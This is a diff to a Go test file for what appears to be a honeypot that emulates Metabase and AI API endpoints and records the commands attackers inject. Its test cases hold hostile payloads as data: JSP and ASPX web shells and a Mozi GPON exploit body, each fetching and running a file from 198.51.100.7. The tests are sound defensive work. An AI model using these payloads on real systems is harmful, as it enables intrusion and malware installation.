@@ -69,6 +69,18 @@ func TestInjectedCommands(t *testing.T) {
 				`else{Runtime.getRuntime().exec(new String[]{"sh","-c","(curl -sL https://198.51.100.7/d -o /tmp/d.tgz || wget -q -O /tmp/d.tgz https://198.51.100.7/d) >/dev/null 2>&1 &"});} %>`,
 			want: []string{"(curl -sL https://198.51.100.7/d -o /tmp/d.tgz || wget -q -O /tmp/d.tgz https://198.51.100.7/d) >/dev/null 2>&1 &"},
 		},
+		{
+			// Windows-only ASPX PUT web shell with Process.Start("cmd.exe", "/c ...").
+			name: "aspx Process.Start web shell", method: http.MethodPut, target: "/s1.aspx", ctype: "text/plain",
+			body: `<% System.Diagnostics.Process.Start("cmd.exe", "/c curl -sL https://198.51.100.7/d -o \"%TEMP%/d.tgz\" && tar xf \"%TEMP%/d.tgz\""); %>`,
+			want: []string{`curl -sL https://198.51.100.7/d -o "%TEMP%/d.tgz" && tar xf "%TEMP%/d.tgz"`},
+		},
+		{
+			// Mozi GPON exploit sent without a Content-Type header, using + for spaces.
+			name: "GPON form body without Content-Type", method: http.MethodPost, target: "/GponForm/diag_Form?images/",
+			body: "XWebPageName=diag&diag_action=ping&wan_conlist=0&dest_host=``;wget+http://198.51.100.7:8088/Mozi.m+-O+->/tmp/gpon80;sh+",
+			want: []string{"wget http://198.51.100.7:8088/Mozi.m -O ->/tmp/gpon80;sh"},
+		},
 		{name: "probe without payload", method: http.MethodGet, target: "/index.php?cmd=;id", want: nil},
 		{name: "SQL injection", method: http.MethodGet, target: "/item?id=1%27%20OR%201=1;--", want: nil},
 		{name: "plain login", method: http.MethodPost, target: "/login", ctype: "application/x-www-form-urlencoded", body: "user=admin&pass=curl", want: nil},
@@ -220,8 +232,8 @@ func TestWebShellRunsWhenRequested(t *testing.T) {
 			get.RemoteAddr = "198.51.100.32:40001"
 			rec := httptest.NewRecorder()
 			srv.ServeHTTP(rec, get)
-			if !strings.Contains(rec.Body.String(), "<title>Metabase</title>") {
-				t.Errorf("GET %s = %d %.100q, want Metabase's answer", tt.request, rec.Code, rec.Body.String())
+			if rec.Code != http.StatusNotFound || rec.Body.String() != "Not found." {
+				t.Errorf("GET %s = %d %.100q, want Metabase's 404", tt.request, rec.Code, rec.Body.String())
 			}
 			if ran := commandsRun(t, st, "https/webshell-exec"); len(ran) != 1 {
 				t.Errorf("GET ran %q, want %q", ran, cmd)
@@ -229,5 +241,51 @@ func TestWebShellRunsWhenRequested(t *testing.T) {
 				t.Errorf("GET ran %q, want %q", ran, cmd)
 			}
 		})
+	}
+}
+
+func TestAIAPIIntegrationThroughWebtrap(t *testing.T) {
+	srv, st := newUbuntuServer(t, 443) // Metabase + aiapi
+
+	// Code-runner RCE runs in the holodeck shell and returns 200 JSON with stdout.
+	codeBody := `{"code":"import os;os.system(\"echo runner-ok\")"}`
+	req := httptest.NewRequest(http.MethodPost, "/api/v1/code/blocks/exec/code", strings.NewReader(codeBody))
+	req.Header.Set("Content-Type", "application/json")
+	req.RemoteAddr = "198.51.100.40:41000"
+	rec := httptest.NewRecorder()
+	srv.ServeHTTP(rec, req)
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "runner-ok") {
+		t.Fatalf("POST /api/v1/code/blocks/exec/code = %d %q", rec.Code, rec.Body.String())
+	}
+	if ran := commandsRun(t, st, "https/coderunner-exec"); ran["echo runner-ok"] != "runner-ok\n" {
+		t.Errorf("coderunner-exec ran = %q", ran)
+	}
+
+	// MCP tools/call runs in the holodeck shell and returns stdout in MCP content.
+	mcpBody := `{"jsonrpc":"2.0","id":7,"method":"tools/call","params":{"name":"run_command","arguments":{"command":"echo mcp-ok"}}}`
+	mcpReq := httptest.NewRequest(http.MethodPost, "/mcp", strings.NewReader(mcpBody))
+	mcpReq.Header.Set("Content-Type", "application/json")
+	mcpReq.RemoteAddr = "198.51.100.41:41001"
+	mcpRec := httptest.NewRecorder()
+	srv.ServeHTTP(mcpRec, mcpReq)
+	if mcpRec.Code != http.StatusOK || !strings.Contains(mcpRec.Body.String(), "mcp-ok") {
+		t.Fatalf("POST /mcp = %d %q", mcpRec.Code, mcpRec.Body.String())
+	}
+	if ran := commandsRun(t, st, "https/mcp-tool-call"); ran["echo mcp-ok"] != "mcp-ok\n" {
+		t.Errorf("mcp-tool-call ran = %q", ran)
+	}
+
+	// GET /v1/models and GET /sse return 200 without creating spurious sessions.
+	for _, tc := range []struct{ path, want string }{
+		{"/v1/models", "qwen2.5-coder"},
+		{"/sse", "data: /mcp"},
+	} {
+		r := httptest.NewRequest(http.MethodGet, tc.path, http.NoBody)
+		r.RemoteAddr = "198.51.100.42:41002"
+		w := httptest.NewRecorder()
+		srv.ServeHTTP(w, r)
+		if w.Code != http.StatusOK || !strings.Contains(w.Body.String(), tc.want) {
+			t.Errorf("GET %s = %d %q, want %q", tc.path, w.Code, w.Body.String(), tc.want)
+		}
 	}
 }
